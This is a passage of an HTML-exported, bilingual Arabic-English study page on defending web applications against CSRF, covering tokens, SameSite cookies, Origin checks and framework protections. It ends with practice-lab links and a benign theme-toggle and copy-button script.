+<p dir="auto">السيرفر بيولّد <strong>Token عشوائي</strong> مرتبط بالـ Session ويحطه في كل فورم، وبيتحقق منه عند الإرسال. صفحة المهاجم <strong>مش هتعرف تقراه</strong> (Same-Origin Policy) فالطلب المزيف بيترفض.</p>
+<pre class="language-html"><code class="language-html is-loaded"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>form</span> <span class="token attr-name">action</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>/change-email<span class="token punctuation">"</span></span> <span class="token attr-name">method</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>POST<span class="token punctuation">"</span></span><span class="token punctuation">&gt;</span></span>
+  <span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>input</span> <span class="token attr-name">type</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>hidden<span class="token punctuation">"</span></span> <span class="token attr-name">name</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>csrf_token<span class="token punctuation">"</span></span> <span class="token attr-name">value</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>9f2c...random...<span class="token punctuation">"</span></span><span class="token punctuation">&gt;</span></span>
+  <span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>input</span> <span class="token attr-name">name</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>email<span class="token punctuation">"</span></span><span class="token punctuation">&gt;</span></span>
+  <span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>button</span><span class="token punctuation">&gt;</span></span>Update<span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>button</span><span class="token punctuation">&gt;</span></span>
+<span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>form</span><span class="token punctuation">&gt;</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<pre class="language-php"><code class="language-php is-loaded"><span class="token comment">// Server-side validation (PHP)</span>
+<span class="token keyword">if</span> <span class="token punctuation">(</span><span class="token operator">!</span><span class="token function">hash_equals</span><span class="token punctuation">(</span><span class="token global">$_SESSION</span><span class="token punctuation">[</span><span class="token string single-quoted-string">'csrf_token'</span><span class="token punctuation">]</span><span class="token punctuation">,</span> <span class="token global">$_POST</span><span class="token punctuation">[</span><span class="token string single-quoted-string">'csrf_token'</span><span class="token punctuation">]</span> <span class="token operator">??</span> <span class="token string single-quoted-string">''</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token punctuation">{</span>
+    <span class="token function">http_response_code</span><span class="token punctuation">(</span><span class="token number">403</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+    <span class="token keyword">exit</span><span class="token punctuation">(</span><span class="token string single-quoted-string">'Invalid CSRF token'</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+<span class="token punctuation">}</span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<p dir="auto"><strong>Token requirements:</strong></p>
+<ul>
+<li dir="auto">Cryptographically random, high entropy</li>
+<li dir="auto"><strong>Tied to the user's session</strong></li>
+<li dir="auto">Validated on <strong>every</strong> state-changing request — <strong>reject if missing/invalid</strong></li>
+<li dir="auto">Never in the URL (it leaks via Referer/logs); not in a cookie only</li>
+</ul>
+<p dir="auto">شروط الـ Token: عشوائي قوي، مربوط بالـ Session، بيتفحص في <strong>كل</strong> request بيغير حاجة (ولو مش موجود ترفض)، ومايتحطش في الـ URL.</p>
+<h3 data-heading="2) `SameSite` cookies — **strong second layer**" dir="auto">2) <code>SameSite</code> cookies — <strong>strong second layer</strong></h3>
+<pre class="language-http"><code class="language-http is-loaded"><span class="token header"><span class="token header-name keyword">Set-Cookie</span><span class="token punctuation">:</span> <span class="token header-value">session=abc123; Secure; HttpOnly; SameSite=Lax</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th>Value</th>
+<th>Behaviour</th>
+<th>بالعربي</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong><code>Strict</code></strong></td>
+<td>Cookie <strong>never</strong> sent on cross-site requests</td>
+<td>عمرها مبتتبعت من موقع تاني</td>
+</tr>
+<tr>
+<td><strong><code>Lax</code></strong> <em>(browser default today)</em></td>
+<td>Sent on cross-site <strong>top-level GET navigation</strong> only; not on POST/iframe/img</td>
+<td>تتبعت بس مع تنقل GET عادي</td>
+</tr>
+<tr>
+<td><strong><code>None</code></strong></td>
+<td>Always sent (needs <code>Secure</code>)</td>
+<td>تتبعت دايماً</td>
+</tr>
+</tbody>
+</table></div>
+<blockquote dir="auto">
+<p>Don't rely on SameSite <strong>alone</strong>. Use it <strong>with</strong> tokens (defense in depth).</p>
+</blockquote>
+<h3 data-heading="3) Double Submit Cookie (stateless alternative)" dir="auto">3) Double Submit Cookie (stateless alternative)</h3>
+<p dir="auto">Send the token <strong>both</strong> in a cookie and in a request parameter/header; the server checks they match. Use a <strong>signed/HMAC</strong> token tied to the session to avoid the subdomain-cookie-injection bypass.</p>
+<h3 data-heading="4) Validate `Origin` / `Referer` headers" dir="auto">4) Validate <code>Origin</code> / <code>Referer</code> headers</h3>
+<p dir="auto">Reject state-changing requests whose <code>Origin</code> (or <code>Referer</code>) is <strong>not your own domain</strong>. Use <strong>strict equality</strong>, not <code>contains</code>. Treat it as a <em>supplement</em>, not the only defense.</p>
+<pre class="language-text"><code class="language-text is-loaded">Origin: https://bank.lab     → allow
+Origin: https://evil.lab     → reject (403)
+(no Origin and no Referer)   → reject for sensitive actions
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<h3 data-heading="5) Custom request headers (for AJAX/APIs)" dir="auto">5) Custom request headers (for AJAX/APIs)</h3>
+<p dir="auto">Require a custom header like <code>X-Requested-With</code> or <code>X-CSRF-Token</code>. Browsers <strong>cannot</strong> add custom headers cross-site without a <strong>CORS preflight</strong>, which you control. Combine with a strict CORS policy (no <code>*</code> with credentials).</p>
+<h3 data-heading="6) Re-authentication / step-up for critical actions" dir="auto">6) Re-authentication / step-up for critical actions</h3>
+<p dir="auto">Ask for the <strong>current password</strong>, OTP, or CAPTCHA before changing password/email or transferring money. The attacker doesn't know it.</p>
+<p dir="auto">اطلب <strong>الباسورد الحالي</strong> أو OTP قبل الأكشنز الحساسة. المهاجم مش هيعرفها.</p>
+<h3 data-heading="7) Use the right HTTP semantics" dir="auto">7) Use the right HTTP semantics</h3>
+<ul>
+<li dir="auto"><strong>Never</strong> change state with <code>GET</code>.</li>
+<li dir="auto">Use <code>POST/PUT/PATCH/DELETE</code> <strong>plus</strong> tokens.</li>
+<li dir="auto">Validate <code>Content-Type</code> strictly (accept <code>application/json</code> only for JSON APIs).</li>
+</ul>
+<h3 data-heading="8) Use built-in framework protection" dir="auto">8) Use built-in framework protection</h3>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th>Framework</th>
+<th>Built-in</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Django</td>
+<td><code>{% csrf_token %}</code> + CsrfViewMiddleware</td>
+</tr>
+<tr>
+<td>Laravel</td>
+<td><code>@csrf</code> + VerifyCsrfToken middleware</td>
+</tr>
+<tr>
+<td>Spring Security</td>
+<td>CSRF enabled by default</td>
+</tr>
+<tr>
+<td>ASP.NET Core</td>
+<td><code>[ValidateAntiForgeryToken]</code></td>
+</tr>
+<tr>
+<td>Express</td>
+<td><code>csurf</code> replacement libs (e.g. <code>csrf-csrf</code>)</td>
+</tr>
+</tbody>
+</table></div>
+<p dir="auto">الفريمورك بتوفر الحماية دي جاهزة. <strong>متقفلهاش</strong> ومتكتبهاش بإيدك.</p>
+<h3 data-heading="Defense summary" dir="auto">Defense summary</h3>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th>Layer</th>
+<th>Control</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Primary</strong></td>
+<td>Anti-CSRF token (per session, validated every time)</td>
+</tr>
+<tr>
+<td><strong>Browser</strong></td>
+<td><code>SameSite=Lax/Strict</code>, <code>Secure</code>, <code>HttpOnly</code></td>
+</tr>
+<tr>
+<td><strong>Headers</strong></td>
+<td>Strict <code>Origin</code>/<code>Referer</code> check, custom headers + CORS</td>
+</tr>
+<tr>
+<td><strong>Sensitive actions</strong></td>
+<td>Re-authentication / OTP / CAPTCHA</td>
+</tr>
+<tr>
+<td><strong>Design</strong></td>
+<td>No state change on GET, strict Content-Type</td>
+</tr>
+<tr>
+<td><strong>Important</strong></td>
+<td><strong>Fix XSS first</strong> — any XSS defeats all CSRF defenses</td>
+</tr>
+</tbody>
+</table></div>
+<blockquote dir="auto">
+<p><strong>Final note — XSS ⟹ CSRF bypass:</strong> if the site has XSS, the attacker's script runs <strong>on the same origin</strong>, so it can read the CSRF token from the page and send a perfectly valid request. <strong>CSRF protection is only as strong as your XSS protection.</strong></p>
+<p><strong>ملحوظة ختامية:</strong> لو الموقع فيه XSS، سكربت المهاجم بيشتغل على نفس الـ Origin فيقدر <strong>يقرا الـ CSRF Token</strong> ويبعت request صح 100%. يعني حماية الـ CSRF مش بتنفع من غير حماية XSS.</p>
+</blockquote>
+<hr>
+<h2 data-heading="Practical" dir="auto">Practical</h2>
+<ol>
+<li dir="auto">DVWA (XSS Reflected / Stored / CSRF)</li>
+<li dir="auto">PortSwigger Web Security Academy</li>
+<li dir="auto">OWASP Juice Shop</li>
+</ol>
+    </main>
+  </div>
+
+  <script>
+    (function() {
+      // 0. «JS 가 돈다»는 표시부터 남긴다 — 이 클래스가 붙어야 테마 토글과 복사 버튼이 보인다.
+      // JS 를 안 돌리는 뷰어에서는 붙지 않으므로 눌러도 소용없는 버튼이 애초에 안 뜬다.
+      // 맨 앞에 두는 이유는 뒤에서 무엇이 잘못돼도 이 표시만은 남게 하려는 것이다.
+      document.documentElement.classList.add('js');
+
+      // 1. 테마 토글 핸들러
+      const toggleBtn = document.getElementById('theme-toggle');
+      const root = document.documentElement;
+
+      const ICON_SUN = '<svg xmlns="http://www.w3.org/2000/svg" width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.93 4.93l1.41 1.41M17.66 17.66l1.41 1.41M2 12h2M20 12h2M6.34 17.66l-1.41 1.41M19.07 4.93l-1.41 1.41"/></svg>';
+      const ICON_MOON = '<svg xmlns="http://www.w3.org/2000/svg" width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 3a6 6 0 0 0 9 9 9 9 0 1 1-9-9Z"/></svg>';
+
+      function updateToggleText(theme) {
+        if (toggleBtn) {
+          toggleBtn.innerHTML = theme === 'dark' ? ICON_SUN : ICON_MOON;
+          toggleBtn.setAttribute('title', theme === 'dark' ? 'Switch to light mode' : 'Switch to dark mode');
+        }
+      }
+
+      function setTheme(theme) {
+        root.setAttribute('data-theme', theme);
+        try {
+          localStorage.setItem('single-html-theme', theme);
+        } catch (e) {}
+        updateToggleText(theme);
+      }
+
+      let savedTheme = 'light';
+      try {
+        savedTheme = localStorage.getItem('single-html-theme') || 'light';
+      } catch (e) {}
+
+      setTheme(savedTheme);
+
+      if (toggleBtn) {
+        toggleBtn.addEventListener('click', function() {
+          const current = root.getAttribute('data-theme') || 'light';
+          setTheme(current === 'dark' ? 'light' : 'dark');
+        });
+      }
+
+      // ── 2. 코드 블록 복사 ──────────────────────────────────────────────
+      //
+      // 복사 방법이 셋인데 **환경을 보고 하나를 «고르지» 않는다.** 되는 것이 나올 때까지
+      // 순서대로 시도한다 — 환경 판정은 틀리면 되는 길까지 막는다(그 방식으로 세 번 틀렸다).
+      //   1. 숨긴 필드 + execCommand   — iOS 에서도 되는 유일한 길. 동기적이라 매달릴 수 없다
+      //   2. 본문 노드 선택 + execCommand — 데스크톱 폴백. iOS 는 편집 가능한 선택만 복사한다
+      //   3. navigator.clipboard        — 매달릴 수 있어 마지막이고 타임아웃을 건다
+      // 셋 다 실패하면 호출부가 본문을 «선택»해 주고 사용자가 직접 복사하게 한다 —
+      // 「복사 실패」가 막다른 길이 되지 않아야 한다.
+
+      const CLIPBOARD_TIMEOUT_MS = 3000;
+
+      function selectNodeContents(el) {
+        try {
+          const sel = window.getSelection();
+          const range = document.createRange();
+          range.selectNodeContents(el);
+          sel.removeAllRanges();
+          sel.addRange(range);
+          return sel;
+        } catch (e) {
+          console.warn('selectNodeContents failed:', e);
+          return null;
+        }
+      }
+
+      // 화면 밖으로 보내면 iOS 에서 선택이 풀리므로 화면 안에 투명하게 둔다. 글자 16px 는
+      // iOS 가 그보다 작은 입력에 포커스가 가면 화면을 확대해 버리기 때문이다.
+      // focus() 와 select() 가 **둘 다** 있어야 한다 — execCommand('copy') 가 복사하는 것은
+      // 「문서 선택」이라, 포커스 없는 필드에 setSelectionRange 만 하면 빈 것을 복사한다.
+      function copyViaHiddenField(text) {
+        let ta = null;
+        try {
+          ta = document.createElement('textarea');
+          ta.value = text;
+          ta.readOnly = false;
+          ta.contentEditable = 'true';
+          ta.style.cssText = 'position:fixed;top:0;left:0;width:1px;height:1px;opacity:0;font-size:16px;';
+          document.body.appendChild(ta);
+          ta.focus();
+          ta.select();
+          ta.setSelectionRange(0, text.length);
+          return document.execCommand('copy');
+        } catch (e) {
+          console.warn('hidden-field copy failed:', e);
+          return false;
+        } finally {
+          if (ta && ta.parentNode) ta.parentNode.removeChild(ta);
+        }
+      }
+
+      function copyViaNodeSelection(el) {
+        const sel = selectNodeContents(el);
+        if (!sel) return false;
+        try {
+          const ok = document.execCommand('copy');
+          if (ok) sel.removeAllRanges();   // 실패하면 선택을 남긴다 — 그게 수동 복사 경로다
+          return ok;
+        } catch (e) {
+          console.warn('node-selection copy failed:', e);
+          return false;
+        }
+      }
+
+      async function copyViaClipboardApi(text) {
+        if (!navigator.clipboard) return false;
+        try {
+          const outcome = await Promise.race([
+            navigator.clipboard.writeText(text).then(function() { return 'done'; }),
+            new Promise(function(resolve) {
+              setTimeout(function() { resolve('timeout'); }, CLIPBOARD_TIMEOUT_MS);
+            })
+          ]);
+          if (outcome === 'done') return true;
+          console.warn('clipboard.writeText did not settle within ' + CLIPBOARD_TIMEOUT_MS + 'ms');
+        } catch (e) {
+          console.warn('clipboard.writeText failed:', e);
+        }
+        return false;
+      }
+
+      async function copyText(text, codeEl) {
+        if (copyViaHiddenField(text)) return true;
+        if (codeEl && copyViaNodeSelection(codeEl)) return true;
+        return copyViaClipboardApi(text);
+      }
+
+      // 버튼은 **옵시디언이 이미 구워 넣은 것에 동작을 매단다.** MarkdownRenderer 의 코드블록
+      // 후처리가 .copy-code-button 까지 함께 굽기 때문이다. 없을 때만 만드는 것은 옵시디언
+      // 버전이 달라 안 구워 주는 경우의 대비책이다 — 「있으면 건너뛴다」로 두면 그 버튼들에
+      // 핸들러가 하나도 붙지 않아, 보이는데 눌러도 아무 일 없는 상태가 된다.
+      document.querySelectorAll('.markdown-body pre').forEach(function(pre) {
+        const codeEl = pre.querySelector('code');
+        if (!codeEl) return;
+
+        let btn = pre.querySelector('.copy-code-button');
+        if (!btn) {
+          btn = document.createElement('button');
+          btn.className = 'copy-code-button';
+          btn.innerHTML = '<svg xmlns="http://www.w3.org/2000/svg" width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="12" height="12" rx="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg>';
+          pre.appendChild(btn);
+        }
+        if (btn.dataset.copyBound) return;
+        btn.dataset.copyBound = '1';
+        btn.type = 'button';
+        btn.setAttribute('aria-label', 'Copy code');
+
+        // 조용히 끝나는 경로를 남기지 않는다 — 누르면 무엇이든 반드시 표시된다.
+        // 예전에는 본문이 비면 아무 표시 없이 return 했고, clipboard 프라미스가 매달리면
+        // 그대로 멈췄다. «눌렀는데 아무 일도 안 일어남» 은 사용자가 원인을 좁힐 수 없는 상태다.
+        btn.addEventListener('click', async function() {
+          const origHtml = btn.innerHTML;
+          const textToCopy = codeEl.innerText || codeEl.textContent || '';
+          let label;
+          if (!textToCopy) {
+            label = 'Nothing to copy';
+          } else if (await copyText(textToCopy, codeEl)) {
+            label = 'Copied';
+          } else if (selectNodeContents(codeEl)) {
+            // 안내 문구를 입력 방식에 맞춘다 — 폰에 «Cmd+C» 를 띄우면 길이 없는 안내가 된다.
+            const touch = window.matchMedia && window.matchMedia('(pointer: coarse)').matches;
+            label = touch ? 'Selected · long-press to copy' : 'Selected · Cmd+C';
+          } else {
+            label = 'Copy failed';
+          }
+          btn.textContent = label;
+          setTimeout(function() { btn.innerHTML = origHtml; }, 2500);
+        });
+      });
+    })();
+  </script>
+</body>
+</html>
